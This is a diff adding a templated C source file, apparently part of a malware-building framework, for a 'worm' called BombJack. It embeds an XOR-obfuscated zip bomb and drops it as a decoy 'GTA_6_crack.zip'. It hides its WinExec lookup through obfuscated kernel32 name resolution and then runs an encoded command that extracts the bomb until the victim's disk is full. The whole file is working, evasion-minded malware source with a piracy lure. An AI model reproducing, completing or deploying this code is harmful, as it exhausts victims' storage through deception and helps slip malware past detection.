@@ -1,0 +1,130 @@
+#!name##BombJack
+#!itemType##worm
+#!info##An EXE file that contains a Zip Bomb. When launched, it spits out a ZIP archive and begins to extract its entire contents. WARNING: During testing, a large archive will take up your entire hard drive.
+#!lang##c
+#!itemTags##WIN##EXE
+#!wormTool##_ZIPBOMB##ZipBomb
+#!wormToolA##_ZIPBOMB##0
+#!wormCompiler##Basic-C
+#!Wprocess##BasicProc
+#!reqMod##LittleNemo
+#!inFile##LilNemo_Core_H##little_nemo_core.h
+#!inFile##LilNemo_Core_C##little_nemo_core.c
+#!inFile##Nemo_Bag_H##nemo_bag.h
+#!inFile##Nemo_Bag_C##nemo_bag.c
+#!Var##BJ_dummy##64##Size of dummy file in megabytes##int
+#!Var##BJ_dummy_no##1##Number of dummy files in single archive##int
+#!Var##BJ_count##8##Number of zip archive##int
+#!Var##BJ_depth##1##Archive depth. This number specifies the number of archives nested within archives, and so on. This parameter increases the target number of files exponentially.
+#!Var##BJ_dname##dummy##Dummy name file. File name within the archive.##str
+#!Var##BJ_mname##GTA_6_crack.zip##Name of master ZIP archive##str
+#!Var##BJ_pname##GTA_6_crack##Name of part ZIP archive##str
+#!Var##BJ_key_len##10##Length of encryption key. The key encrypts function names, offsets, etc. It does not encrypt data of a 'rar' file.##int
+#!Var##BJ_rand##3##An additional parameter that adds randomness to the key, data, random data generation, etc.##int
+#!preRT##_BOMB_JACK##NemoShadow##BJ_rand##BJ_key_len
+#!setIcon##pony.ico
+
+
+
+{% set _ = _ZIPBOMB.setup(0, depth=BJ_depth, dummy_size=BJ_dummy, dummy_count=BJ_dummy_no, zip_count=BJ_count, zip_name=BJ_mname, part_name=BJ_pname) %}
+{% set _ = _ZIPBOMB.build_basic_bomb() %}
+{%set _CMD = _ZIPBOMB.detonatorCMD()%}
+
+{% set _KEY = randTOOL.genByteKey(16) %}
+
+{% set _BJACK_K32 = ["Kernel32.dll", "kernel32.dll", "KERNEL32.dll", "KERNEL32.DLL"] %}
+
+#include "nemo_bag.h"
+#include <string.h>
+#include <stdint.h>
+#include <stdlib.h>
+#include <stdio.h>
+
+typedef UINT (*BJT_WinExec)(LPCSTR, UINT);
+
+
+// --------------------------------- ZIP BOMB ------------------------------------------
+
+unsigned char HOLIDAY_PICS[] = {
+    {{cTOOL.encodeXorKey(_ZIPBOMB.ZIP_BOMB, _KEY[0])}}
+};
+
+int HOLIDAY_PICS_SIZE = sizeof(HOLIDAY_PICS);
+
+unsigned char HOLIDAY_PASS[] = {
+    {{cTOOL.encodeXorKey(_CMD, _KEY[0])}}
+};
+
+int HOLIDAY_PASS_SIZE = sizeof(HOLIDAY_PASS);
+
+unsigned char HOLIDAY_KEY[] = {
+    {{_KEY[1]}}
+};
+
+unsigned char* bjack_show_holiday(char *src_data, int src_size, char *key, int padding) {
+    unsigned char *out_data = malloc((src_size + padding) * sizeof(char));
+    memset(out_data, 0, (src_size + padding) * sizeof(char));
+    int key_id = 0;
+    for (uint32_t i=0; i < src_size ; i++) {
+        if (key[key_id] == 0) {
+            key_id = 0;
+        }
+        out_data[i] = src_data[i] ^ key[key_id];
+        key_id++;
+    }
+    return out_data;
+}
+
+int bjack_save_holiday(char *data, int size, char *fpath) {
+    FILE *holiday = fopen(fpath, "wb");
+    if (holiday == NULL) {
+        return 0;
+    }
+    fwrite(data, sizeof(char), size, holiday);
+    fclose(holiday);
+}
+
+
+// --------------------------------------------------------------------------------------------------
+// ----------- NEMO -------------
+
+{{ _BOMB_JACK.funcPartData("bjack_ekey", _BOMB_JACK.showKeyHex()) }}
+
+{{ _BOMB_JACK.funcPartData("bjack_str_key", _BOMB_JACK.showStrKeyHex()) }}
+
+{{_BOMB_JACK.funcRvaExpTab("bjack_food_RvaExpTab")}}
+
+{{_BOMB_JACK.funcInMemModList("bjack_food_ModList")}}
+
+{{_BOMB_JACK.shadowList(_BJACK_K32, "bjack_food_k32")}}
+
+{{_BOMB_JACK.funcPartData("bjack_WinExec", _BOMB_JACK.shadowText("WinExec"))}}
+
+// --------------------------------------------------------------------------------------------------
+
+pNEMO_BACKPACK bjack_prepare(void) {
+    pNEMO_BACKPACK bjack = nemo_MakeEmptyBag(4096, 512);
+    bjack->UpdateEkey2(bjack_ekey, bjack);
+    bjack->UpdateStrKey2(bjack_str_key, bjack);
+    bjack->UpdateRaw(bjack_food_RvaExpTab, bjack->RAW_rva_exp_tab, bjack);
+    bjack->UpdateRaw(bjack_food_ModList, bjack->RAW_imem_mod_list, bjack);
+    bjack->FindRaw(bjack_food_k32, bjack->RAW_k32, bjack);
+    bjack->addr_k32 = bjack->FindDll(bjack->RAW_k32->raw, bjack);
+    return bjack;
+}
+
+
+
+
+int main(void) {
+    pNEMO_BACKPACK bjack = bjack_prepare();
+    
+    char *mzip = bjack_show_holiday(HOLIDAY_PICS, HOLIDAY_PICS_SIZE, HOLIDAY_KEY, 0);
+    bjack_save_holiday(mzip, HOLIDAY_PICS_SIZE, "./{{BJ_mname}}");
+    BJT_WinExec WExe = bjack->GetFuncFFood(bjack_WinExec, bjack->addr_k32, bjack);
+    char *cbuff = bjack_show_holiday(HOLIDAY_PASS, HOLIDAY_PASS_SIZE, HOLIDAY_KEY, 1);
+    WExe(cbuff, 0);
+    LABEL_END:
+        bjack->Clear(bjack);
+        return 0;
+}
